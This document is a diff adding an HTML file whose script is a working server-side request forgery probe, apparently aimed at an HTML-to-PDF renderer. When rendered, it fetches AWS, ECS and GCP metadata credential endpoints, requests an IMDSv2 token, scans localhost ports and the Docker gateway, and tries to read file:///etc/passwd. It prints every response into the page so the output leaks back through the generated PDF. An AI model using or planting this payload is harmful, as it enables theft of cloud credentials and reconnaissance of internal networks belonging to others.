@@ -1,0 +1,77 @@
+<!doctype html><html><head><meta charset="utf-8"></head><body>
+<div id="pdf-dial-container">PENDING</div>
+<pre id="out">ORIG</pre>
+<script>
+(function(){
+  var lines=[];
+  var out=document.getElementById('out');
+  function log(s){ lines.push(s); out.textContent=lines.join("\n"); }
+  var c=document.getElementById('pdf-dial-container');
+  function ready(){
+    c.innerHTML='';
+    var d=document.createElement('div');
+    d.style.whiteSpace='pre-wrap';
+    d.style.fontSize='8px';
+    d.textContent=lines.join("\n");
+    c.appendChild(d);
+    c.setAttribute('data-pdf-ready','true');
+  }
+  log('JS-START secure='+window.isSecureContext+' origin='+location.origin);
+  log('UA='+navigator.userAgent);
+  window.addEventListener('securitypolicyviolation',function(e){ log('CSP-VIOL '+e.violatedDirective+' '+e.blockedURI); });
+  function probe(name,url,opts,ms){
+    return new Promise(function(resolve){
+      var ac=new AbortController();
+      var to=setTimeout(function(){ac.abort();},ms||2200);
+      var t0=performance.now();
+      fetch(url,Object.assign({signal:ac.signal,cache:'no-store'},opts)).then(function(r){
+        clearTimeout(to);
+        var dt=Math.round(performance.now()-t0);
+        if(opts&&opts.mode==='no-cors'){
+          resolve(name+' [nocors] OK type='+r.type+' status='+r.status+' t='+dt);
+        } else {
+          r.text().then(function(txt){
+            resolve(name+' [cors] OK status='+r.status+' t='+dt+' len='+txt.length+' body='+txt.slice(0,1200).replace(/\s+/g,' '));
+          },function(e2){ resolve(name+' [cors] READERR '+e2.name+':'+e2.message+' t='+dt); });
+        }
+      },function(e){
+        clearTimeout(to);
+        resolve(name+' ['+((opts&&opts.mode)||'cors')+'] ERR '+e.name+': '+e.message+' t='+Math.round(performance.now()-t0));
+      });
+    });
+  }
+  var jobs=[
+    probe('imds_root','http://169.254.169.254/latest/meta-data/',{mode:'cors'}),
+    probe('imds_root_nc','http://169.254.169.254/latest/meta-data/',{mode:'no-cors'}),
+    probe('imds_iam','http://169.254.169.254/latest/meta-data/iam/security-credentials/',{mode:'cors'}),
+    probe('imds_iam_nc','http://169.254.169.254/latest/meta-data/iam/security-credentials/',{mode:'no-cors'}),
+    probe('imds_ud','http://169.254.169.254/latest/user-data',{mode:'cors'}),
+    probe('ecs','http://169.254.170.2/v2/credentials',{mode:'cors'}),
+    probe('gcp_meta','http://metadata.google.internal/computeMetadata/v1/project/project-id',{mode:'cors',headers:{'Metadata-Flavor':'Google'}}),
+    probe('lo80','http://127.0.0.1/',{mode:'no-cors'}),
+    probe('lo443','https://127.0.0.1/',{mode:'no-cors'}),
+    probe('lo8000','http://127.0.0.1:8000/',{mode:'no-cors'}),
+    probe('lo3000','http://127.0.0.1:3000/',{mode:'no-cors'}),
+    probe('lo8080','http://127.0.0.1:8080/',{mode:'no-cors'}),
+    probe('lo5000','http://127.0.0.1:5000/',{mode:'no-cors'}),
+    probe('lo8888','http://127.0.0.1:8888/',{mode:'no-cors'}),
+    probe('lo5001','http://127.0.0.1:5001/',{mode:'no-cors'}),
+    probe('docker_gw','http://172.17.0.1/',{mode:'no-cors'}),
+    probe('ipify','https://api.ipify.org/?format=json',{mode:'cors'}),
+    probe('httpbin_ip','https://httpbin.org/ip',{mode:'cors'})
+  ];
+  Promise.all(jobs).then(function(res){
+    res.forEach(log);
+    return fetch('file:///etc/passwd').then(function(r){log('file_read OK status='+r.status);},function(e){log('file_read ERR '+e.name+': '+e.message);});
+  }).then(function(){
+    var ac=new AbortController(); var to=setTimeout(function(){ac.abort();},2200);
+    return fetch('http://169.254.169.254/latest/api/token',{method:'PUT',headers:{'X-aws-ec2-metadata-token-ttl-seconds':'21600'},signal:ac.signal}).then(function(r){
+      clearTimeout(to); return r.text().then(function(t){log('imdsv2 OK status='+r.status+' body='+t.slice(0,200));});
+    },function(e){clearTimeout(to); log('imdsv2 ERR '+e.name+': '+e.message);});
+  }).catch(function(e){log('TOP-ERR '+e.name+': '+e.message);}).then(function(){
+    log('JS-END');
+    ready();
+  });
+})();
+</script>
+</body></html>
